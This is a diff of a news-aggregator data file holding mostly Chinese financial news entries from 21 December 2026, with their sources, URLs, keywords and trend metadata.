+     "summary": "12月21日早盘影视院线板块表现强势，板块中上海电影涨停；ST华谊、华智数媒涨超10%；华策影视、百纳千成、中广天择等跟涨。 行业迎来多个利好消息 在市场人士看来，影视院线板块的走强，与行业的多个利好消息有关。一是贺岁档票房的走高。据央视新闻报道，今年贺岁档有超过70部影片上映，截至12月21日，2026年贺岁档（11月27日—12月31日）档期总票房（含预售）突破14亿。 其中《复联5》内地票房已突破8亿元，北美首周票房达到3.65亿美元，全球首周票房为9.75亿美元。央视",
+     "source": "东方财富资讯",
+     "agenda_layer": "market",
+     "language": "zh",
+     "id": "a371b1f31662",
+     "keywords_zh": [
+      "财经 / 宏观"
+     ],
+     "event_type": "",
+     "related_assets": [
+      "国投白银LOF",
+      "黄金ETF华安"
+     ],
+     "relevance_score": 3,
+     "topic_id": "story:a371b1f31662",
+     "cluster_size": 1,
+     "sources": [
+      "东方财富资讯"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "market"
+     ],
+     "cluster_urls": [
+      {
+       "source": "东方财富资讯",
+       "title": "产业迎来景气修复？影视院线整体走强 融资客最新抢筹6股（名单）",
+       "url": "https://finance.eastmoney.com/news/11139,202612213960104364.html"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       23
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "market"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
      "title": "Nvidia customer Megaspeed could face further action in Singapore",
      "url": "https://www.cnbc.com/2026/12/21/nvidia-megaspeed-action-singapore.html",
-     "time": "12-21 10:02",
-     "ts": 1797818554,
+     "time": "12-21 11:38",
+     "ts": 1797824281,
      "summary": "Nvidia customer Megaspeed could face further action in Singapore, days after the U.S. blacklisted its Indonesian unit over chip diversion risks.",
      "source": "CNBC",
      "agenda_layer": "market",
@@ -23443,11 +24981,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       1
+       1,
+       24
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -23463,431 +25002,52 @@ window.DATA = {
      }
     },
     {
-     "title": "生物制品板块震荡走强 义翘神州20CM涨停",
-     "url": "https://finance.eastmoney.com/news/11440,202612213960027918.html",
-     "time": "12-21 09:58",
-     "ts": 1797818288,
-     "summary": "生物制品板块震荡走强，义翘神州20CM涨停，百普赛斯、近岸蛋白涨超10%，东宝生物、诺唯赞、康希诺、双成药业、信诺维跟涨。",
-     "source": "东方财富股票",
+     "title": "OpenAI shuts down experimental AI model after agents pursue unauthorized goals",
+     "url": "https://seekingalpha.com/news/4684881-openai-shuts-down-experimental-ai-model-after-agents-pursue-unauthorized-goals",
+     "time": "12-21 10:47",
+     "ts": 1797821260,
+     "summary": "",
+     "source": "Seeking Alpha",
      "agenda_layer": "market",
-     "language": "zh",
-     "id": "b475e9e34552",
+     "language": "en",
+     "id": "2abbdd3877bf",
      "keywords_zh": [
-      "财经 / 宏观"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:b475e9e34552",
-     "cluster_size": 1,
-     "sources": [
-      "东方财富股票"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "东方财富股票",
-       "title": "生物制品板块震荡走强 义翘神州20CM涨停",
-       "url": "https://finance.eastmoney.com/news/11440,202612213960027918.html"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       2
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "利好引爆！601360，1分钟涨停，封单量超194万手",
-     "url": "https://finance.eastmoney.com/news/11215,202612213960029866.html",
-     "time": "12-21 09:55",
-     "ts": 1797818100,
-     "summary": "利好来袭。 12月21日，大数据概念早盘走强，截至发稿，三六零（601360）开盘1分钟即涨停，封单量超194万手。 此外，安恒信息、三未信安、宇信科技20%涨停，中新赛克、格尔软件、太极股份、信雅达等多股亦涨停。 消息面上，12月20日，国家数据局就《国家数据基础设施建设行动计划（公开征求意见稿）》（简称《行动计划》）公开征求意见。 《行动计划》提出，“十五五”时期数据基础设施建设分两阶段安排。一是三年夯基。到2028年，深入开展数据基础设施建设试点试验，率先实现重点行业领",
-     "source": "东方财富股票",
-     "agenda_layer": "market",
-     "language": "zh",
-     "id": "9c3cfa43c17d",
-     "keywords_zh": [
-      "财经 / 宏观"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:9c3cfa43c17d",
-     "cluster_size": 1,
-     "sources": [
-      "东方财富股票"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "东方财富股票",
-       "title": "利好引爆！601360，1分钟涨停，封单量超194万手",
-       "url": "https://finance.eastmoney.com/news/11215,202612213960029866.html"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       3
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "星环聚能完成股改",
-     "url": "https://finance.eastmoney.com/news/1416,202612213960026795.html",
-     "time": "12-21 09:54",
-     "ts": 1797818080,
-     "summary": "企查查APP显示，近日，上海星环聚能科技有限公司发生变更，企业名称变更为上海星环聚能科技股份有限公司，企业类型由其他有限责任公司变更为其他股份有限公司（非上市），同时主要人员发生变更。企查查信息显示，该公司成立于2021年10月，注册资本209.01万元，经营范围包含：新兴能源技术研发；新材料技术研发；发电技术服务等。公开信息显示，星环聚能是中国首批聚变能创业企业，采用重复重联球形托卡马克技术路线，目前已建成并成功运行SUNIST-2（与清华合作）。（文章来源：人民财讯）",
-     "source": "东方财富股票",
-     "agenda_layer": "market",
-     "language": "zh",
-     "id": "a1aac1df9880",
-     "keywords_zh": [
-      "财经 / 宏观"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:a1aac1df9880",
-     "cluster_size": 1,
-     "sources": [
-      "东方财富股票"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "东方财富股票",
-       "title": "星环聚能完成股改",
-       "url": "https://finance.eastmoney.com/news/1416,202612213960026795.html"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       4
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "科创板IPO“长跑选手”思哲睿撤单：提交注册三年半未果 原拟募资20.29亿元",
-     "url": "https://finance.eastmoney.com/news/11134,202612213960028119.html",
-     "time": "12-21 09:54",
-     "ts": 1797818069,
-     "summary": "《科创板日报》12月21日讯（记者王楚凡） 近日，上交所最新审核动态显示，哈尔滨思哲睿智能医疗设备股份有限公司（下称：“思哲睿”）主动撤回首次公开发行股票并在科创板上市的注册申请文件，该IPO项目正式终止注册。 这家国产腔镜手术机器人领域的代表性企业，科创板征程在提交注册三年半后，最终止步发行环节。 2020年至2022年未形成主营业务收入 公开信息显示，思哲睿的科创板IPO申报于2022年10月31日获受理，由中信证券担任保荐机构，计划募资20.29亿元。2023年6月1日",
-     "source": "东方财富股票",
-     "agenda_layer": "market",
-     "language": "zh",
-     "id": "db06593b8042",
-     "keywords_zh": [
-      "机器人"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:db06593b8042",
-     "cluster_size": 1,
-     "sources": [
-      "东方财富股票"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "东方财富股票",
-       "title": "科创板IPO“长跑选手”思哲睿撤单：提交注册三年半未果 原拟募资20.29亿元",
-       "url": "https://finance.eastmoney.com/news/11134,202612213960028119.html"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       5
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "金科股份开盘砸停！连续6天跌停 面值退市难逃了",
-     "url": "https://finance.eastmoney.com/news/1344,202612213960026275.html",
-     "time": "12-21 09:53",
-     "ts": 1797818020,
-     "summary": "12月21日9时30分，金科股份(000656)开盘跌停，报0.46元，当日成交0.01亿元，近5日跌41.03%，最新市值49亿元，连续6个交易日跌停。 12月16日盘后，金科股份（000656.SZ）披露《关于公司股票存在可能因股价低于面值被终止上市的第八次风险提示公告》。截至当日收盘，公司股价报0.63元，已连续16个交易日低于1元。作为深交所主板上市公司，金科股份即便在剩余4个交易日内连续涨停，也无法重返1元面值。 金科股份为深交所主板上市公司，主营业务以房地产销售和",
-     "source": "东方财富股票",
-     "agenda_layer": "market",
-     "language": "zh",
-     "id": "88bea399417b",
-     "keywords_zh": [
-      "财经 / 宏观"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:88bea399417b",
-     "cluster_size": 1,
-     "sources": [
-      "东方财富股票"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "东方财富股票",
-       "title": "金科股份开盘砸停！连续6天跌停 面值退市难逃了",
-       "url": "https://finance.eastmoney.com/news/1344,202612213960026275.html"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       6
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "华为算力概念震荡反弹 浙大网新涨停",
-     "url": "https://finance.eastmoney.com/news/1354,202612213960026111.html",
-     "time": "12-21 09:53",
-     "ts": 1797818020,
-     "summary": "早盘华为算力概念震荡反弹，浙大网新涨停，彩讯股份、云天励飞、华宇软件、天源迪科、云鼎科技、常山北明跟涨。消息面上，记者获悉，B站 IndexTTS 2.5 语音模型的训练是基于华为昇腾NPU实现的，针对训练开销最大的 T2S 自监督训练开展五项协同优化，将单步训练耗时缩短60%以上。",
-     "source": "东方财富股票",
-     "agenda_layer": "market",
-     "language": "zh",
-     "id": "318e12b3b3bc",
-     "keywords_zh": [
-      "财经 / 宏观"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:318e12b3b3bc",
-     "cluster_size": 1,
-     "sources": [
-      "东方财富股票"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "东方财富股票",
-       "title": "华为算力概念震荡反弹 浙大网新涨停",
-       "url": "https://finance.eastmoney.com/news/1354,202612213960026111.html"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       7
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "微软CEO建议按算力成本提供AI网络防御服务",
-     "url": "http://www.eeo.com.cn/2026/1221/1134021.shtml",
-     "time": "12-21 09:52",
-     "ts": 1797817940,
-     "summary": "中新经纬12月21日电 当地时间12月20日，微软首席执行官纳德拉在社交媒体平台发文，提出将不同的先进AI模型整合到一套网络防御系统中，并按算力成本定价，以降低企业抵御网络攻击的开支。来源：社交媒体平台截图纳德拉认为，AI降低了发起网络攻击的门槛，也压缩了企业修补漏洞的时间。过去，...",
-     "source": "经济观察网",
-     "agenda_layer": "market",
-     "language": "zh",
-     "id": "9c92cc36ea6c",
-     "keywords_zh": [
-      "微软",
       "人工智能"
      ],
      "event_type": "",
      "related_assets": [],
      "relevance_score": 0,
-     "topic_id": "story:9c92cc36ea6c",
+     "topic_id": "story:2abbdd3877bf",
      "cluster_size": 1,
      "sources": [
-      "经济观察网"
+      "Seeking Alpha"
      ],
      "languages": [
-      "zh"
+      "en"
      ],
      "agenda_layers": [
       "market"
      ],
      "cluster_urls": [
       {
-       "source": "经济观察网",
-       "title": "微软CEO建议按算力成本提供AI网络防御服务",
-       "url": "http://www.eeo.com.cn/2026/1221/1134021.shtml"
+       "source": "Seeking Alpha",
+       "title": "OpenAI shuts down experimental AI model after agents pursue unauthorized goals",
+       "url": "https://seekingalpha.com/news/4684881-openai-shuts-down-experimental-ai-model-after-agents-pursue-unauthorized-goals"
       }
      ],
      "trajectory": {
       "label": "new",
       "points": [
-       8
+       25
       ],
       "observations": 1,
-      "first_seen": 1797820161
+      "first_seen": 1797832173
      },
      "resonance": {
       "confirmed": false,
       "source_count": 1,
       "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "低空经济“收敛”",
-     "url": "http://www.eeo.com.cn/2026/1221/1134010.shtml",
-     "time": "12-21 09:41",
-     "ts": 1797817301,
-     "summary": "此前，业内一度把2026年视为“适航大年”。如今，多家整机厂推迟了载人机型的取证计划，有的要等到2028年甚至更晚。在一些业内人士看来，低空经济要实现大规模商业运营，可能还得等五年，甚至更久。",
-     "source": "经济观察网",
-     "agenda_layer": "market",
-     "language": "zh",
-     "id": "ddee4ea56e7f",
-     "keywords_zh": [
-      "财经 / 宏观"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:ddee4ea56e7f",
-     "cluster_size": 1,
-     "sources": [
-      "经济观察网"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "经济观察网",
-       "title": "低空经济“收敛”",
-       "url": "http://www.eeo.com.cn/2026/1221/1134010.shtml"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       9
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
+       "en"
       ],
       "agenda_layers": [
        "market"
@@ -23930,11 +25090,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       10
+       10,
+       26
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -23942,671 +25103,6 @@ window.DATA = {
       "source_count": 1,
       "languages": [
        "en"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "付鹏：明年年中将是AI盈利生死线，一旦三季度美国经济放缓，全球将进入“比烂”游戏｜Alpha峰会",
-     "url": "https://wallstreetcn.com/articles/3788532",
-     "time": "12-21 09:34",
-     "ts": 1797816889,
-     "summary": "12月19日，在华尔街见闻与中欧国际工商学院联合主办的「Alpha峰会」上，著名经济学家付鹏发表了题为《AI时代的全球资产周期》的演讲。 他认为，2026年全球资本市场完成了从宏观流动性、中观产业到微观结构的教科书式切换：随着互联网巨头自由现金流转负并开始债权、股权融资，AI投资已正式结束一级市场风投逻辑的上半场，转入二级市场追问投资回报率（ROI）的下半场。资本市场最多等到2027年年中，若届时AI应用层仍无法证明商业模式的可持续性，对资本开支的质疑将演变为“AI是泡沫”乃",
-     "source": "华尔街见闻",
-     "agenda_layer": "market",
-     "language": "zh",
-     "id": "078c447fc2c3",
-     "keywords_zh": [
-      "人工智能",
-      "AI资本开支"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:078c447fc2c3",
-     "cluster_size": 1,
-     "sources": [
-      "华尔街见闻"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "华尔街见闻",
-       "title": "付鹏：明年年中将是AI盈利生死线，一旦三季度美国经济放缓，全球将进入“比烂”游戏｜Alpha峰会",
-       "url": "https://wallstreetcn.com/articles/3788532"
-      }
-     ],
-     "trajectory": {
-      "label": "steady",
-      "points": [
-       11,
-       11
-      ],
-      "observations": 2,
-      "first_seen": 1797759993
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 2
-     }
-    },
-    {
-     "title": "心理学上有个词叫：代际传递（你在重复过去的创伤，却可能并不自知）",
-     "url": "http://www.eeo.com.cn/2026/1221/1128926.shtml",
-     "time": "12-21 09:31",
-     "ts": 1797816662,
-     "summary": "一个会道歉的父母，养出来的孩子才敢犯错，才敢说真话。因为他知道——关系断不了。",
-     "source": "经济观察网",
-     "agenda_layer": "market",
-     "language": "zh",
-     "id": "7f556ecf7fc3",
-     "keywords_zh": [
-      "财经 / 宏观"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:7f556ecf7fc3",
-     "cluster_size": 1,
-     "sources": [
-      "经济观察网"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "经济观察网",
-       "title": "心理学上有个词叫：代际传递（你在重复过去的创伤，却可能并不自知）",
-       "url": "http://www.eeo.com.cn/2026/1221/1128926.shtml"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       12
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "12月21日集合竞价：粤宏远Ａ、海能达3连板",
-     "url": "https://stock.eastmoney.com/news/11752,202612213960003546.html",
-     "time": "12-21 09:26",
-     "ts": 1797816370,
-     "summary": "12月21日，三大指数开盘涨跌互现，上证指数低开0.17%，深证成指高开0.16%，创业板指高开0.24%。板块方面，公交领涨，海汽集团涨10.02%，公路货运、横向通用软件等开盘涨幅居前。 个股方面，5股竞价涨停，其中粤宏远Ａ3连板、海能达3连板、凯撒旅业2连板、龙洲股份2连板、海汽集团2连板。 免责声明：本文基于AI生产，仅供参考，不构成任何投资建议，据此操作风险自担。东方财富发布此内容旨在传播更多信息，与本平台立场无关。东方财富力求但不保证数据的完全准确，如有错漏请以中",
-     "source": "东方财富资讯",
-     "agenda_layer": "market",
-     "language": "zh",
-     "id": "295969c38fc0",
-     "keywords_zh": [
-      "人工智能",
-      "产品发布"
-     ],
-     "event_type": "产品发布",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "topic:44c0bd6213c7",
-     "cluster_size": 1,
-     "sources": [
-      "东方财富资讯"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "东方财富资讯",
-       "title": "12月21日集合竞价：粤宏远Ａ、海能达3连板",
-       "url": "https://stock.eastmoney.com/news/11752,202612213960003546.html"
-      }
-     ],
-     "trajectory": {
-      "label": "decay",
-      "points": [
-       4,
-       34,
-       9,
-       5,
-       2,
-       14,
-       3,
-       13
-      ],
-      "observations": 24,
-      "first_seen": 1785806350
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 4,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 18
-     }
-    },
-    {
-     "title": "两市融资余额减少64.88亿元",
-     "url": "http://www.eeo.com.cn/2026/1221/1133989.shtml",
-     "time": "12-21 09:26",
-     "ts": 1797816370,
-     "summary": "【两市融资余额减少64.88亿元】截至12月18日，上交所融资余额报11528.46亿元，较前一交易日减少31.95亿元；深交所融资余额报10372.58亿元，较前一交易日减少32.93亿元；两市合计21901.04亿元，较前一交易日减少64.88亿元。（中新经纬APP）",
-     "source": "经济观察网",
-     "agenda_layer": "market",
-     "language": "zh",
-     "id": "9ea479a12227",
-     "keywords_zh": [
-      "财经 / 宏观"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:9ea479a12227",
-     "cluster_size": 1,
-     "sources": [
-      "经济观察网"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "经济观察网",
-       "title": "两市融资余额减少64.88亿元",
-       "url": "http://www.eeo.com.cn/2026/1221/1133989.shtml"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       14
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "阿里、字节和腾讯正推动缩减与三星和SK海力士的长期内存芯片合同",
-     "url": "https://finance.eastmoney.com/news/1345,202612213959998812.html",
-     "time": "12-21 09:14",
-     "ts": 1797815649,
-     "summary": "12月21日，财闻海外资讯援引The Information报道，阿里巴巴、字节跳动和腾讯正推动缩减与三星和SK海力士的长期内存芯片合同，原因是美国限制措施导致其人工智能芯片供应受阻。 报道称，这可能是首个迹象表明存储芯片制造商在近期短缺期间签署的多年期协议，将在需求转向时无法维持。 12月21日，财闻海外资讯援引路透社报道，美国参议院周日凌晨通过芯片出口管制法案。该法案将赋予国会对先进芯片出口的管控权，对企业追踪芯片流向提出新要求，以打击走私活动，并要求美国盟友进一步限制销",
-     "source": "东方财富资讯",
-     "agenda_layer": "market",
-     "language": "zh",
-     "id": "71c042cae605",
-     "keywords_zh": [
-      "SK海力士",
-      "人工智能",
-      "存储芯片"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:71c042cae605",
-     "cluster_size": 1,
-     "sources": [
-      "东方财富资讯"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "东方财富资讯",
-       "title": "阿里、字节和腾讯正推动缩减与三星和SK海力士的长期内存芯片合同",
-       "url": "https://finance.eastmoney.com/news/1345,202612213959998812.html"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       15
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "为人类更加美好未来提供“命运共同体”的中国方案——深刻领悟马克思主义共同体理论中国化时代化新成果",
-     "url": "http://www.eeo.com.cn/2026/1221/1133981.shtml",
-     "time": "12-21 09:08",
-     "ts": 1797815280,
-     "summary": "在新时代，构建人类命运共同体已经从中国倡议扩大为国际共识，从美好愿景转化为丰富实践，正在推动当今世界面貌发生积极而深刻的变化。",
-     "source": "经济观察网",
-     "agenda_layer": "market",
-     "language": "zh",
-     "id": "77740dd5ce26",
-     "keywords_zh": [
-      "财经 / 宏观"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:77740dd5ce26",
-     "cluster_size": 1,
-     "sources": [
-      "经济观察网"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "经济观察网",
-       "title": "为人类更加美好未来提供“命运共同体”的中国方案——深刻领悟马克思主义共同体理论中国化时代化新成果",
-       "url": "http://www.eeo.com.cn/2026/1221/1133981.shtml"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       16
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "中邮理财：30+养老早规划，第三支柱政策给你撑腰",
-     "url": "http://www.eeo.com.cn/2026/1221/1131169.shtml",
-     "time": "12-21 09:03",
-     "ts": 1797814982,
-     "summary": "",
-     "source": "经济观察网",
-     "agenda_layer": "market",
-     "language": "zh",
-     "id": "d91b81333eb0",
-     "keywords_zh": [
-      "财经 / 宏观"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:d91b81333eb0",
-     "cluster_size": 1,
-     "sources": [
-      "经济观察网"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "经济观察网",
-       "title": "中邮理财：30+养老早规划，第三支柱政策给你撑腰",
-       "url": "http://www.eeo.com.cn/2026/1221/1131169.shtml"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       17
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "12月LPR保持不变：1年期3.0% 5年期以上3.5%",
-     "url": "https://bank.eastmoney.com/news/1174,202612213959992667.html",
-     "time": "12-21 09:02",
-     "ts": 1797814966,
-     "summary": "2026年最后一次贷款市场报价利率（LPR）报价出炉，1年期和5年期以上LPR均连续19个月不变。 中国人民银行授权全国银行间同业拆借中心公布，2026年12月21日，贷款市场报价利率（LPR）为：1年期LPR为3.00%，5年期以上LPR为3.50%，均较上月保持不变，以上LPR在下一次发布LPR之前有效。 LPR上一次调整是在2025年5月，当时1年期和5年期以上LPR均下调10个基点。随后保持不变至今。 贷款利率持续保持低位。最新数据显示，11月，企业新发放贷款（本外币",
-     "source": "东方财富资讯",
-     "agenda_layer": "market",
-     "language": "zh",
-     "id": "2c73adec744a",
-     "keywords_zh": [
-      "产品发布"
-     ],
-     "event_type": "产品发布",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:2c73adec744a",
-     "cluster_size": 1,
-     "sources": [
-      "东方财富资讯"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "东方财富资讯",
-       "title": "12月LPR保持不变：1年期3.0% 5年期以上3.5%",
-       "url": "https://bank.eastmoney.com/news/1174,202612213959992667.html"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       18
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "“AI领头羊”光环也不顶用？OpenAI面临更严苛借贷条件 市场愈发担忧其偿债能力",
-     "url": "https://finance.eastmoney.com/news/1344,202612213959992125.html",
-     "time": "12-21 09:01",
-     "ts": 1797814874,
-     "summary": "当地时间周日，援引知情人士消息称，随着市场对OpenAI偿债能力的担忧升温，OpenAI的债权方正在对其设置更严格的审核标准。 OpenAI面临更高贷款要求 近期有报道称，OpenAI近几周正接洽多家银行，计划在上市前扩充其数十亿美元规模的循环信贷额度。 然而消息人士透露，OpenAI在寻求以芯片作为抵押获得融资时，正面临贷款机构提出的更高要求，包括缩短贷款融资合同期限。 在近期的融资谈判中，贷款机构要求将合同期限从通常的5年缩短至最短3年。 报道援引一名投资者的话称：“现在",
-     "source": "东方财富资讯",
-     "agenda_layer": "market",
-     "language": "zh",
-     "id": "5d3cf47f623c",
-     "keywords_zh": [
-      "人工智能"
-     ],
-     "event_type": "",
-     "related_assets": [
-      "国投白银LOF",
-      "黄金ETF华安"
-     ],
-     "relevance_score": 3,
-     "topic_id": "story:5d3cf47f623c",
-     "cluster_size": 1,
-     "sources": [
-      "东方财富资讯"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "东方财富资讯",
-       "title": "“AI领头羊”光环也不顶用？OpenAI面临更严苛借贷条件 市场愈发担忧其偿债能力",
-       "url": "https://finance.eastmoney.com/news/1344,202612213959992125.html"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       19
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "美债六年来第五次跑输现金！逾四十年来最长债市寒冬何时结束？",
-     "url": "https://bond.eastmoney.com/news/1326,202612213959991852.html",
-     "time": "12-21 09:00",
-     "ts": 1797814819,
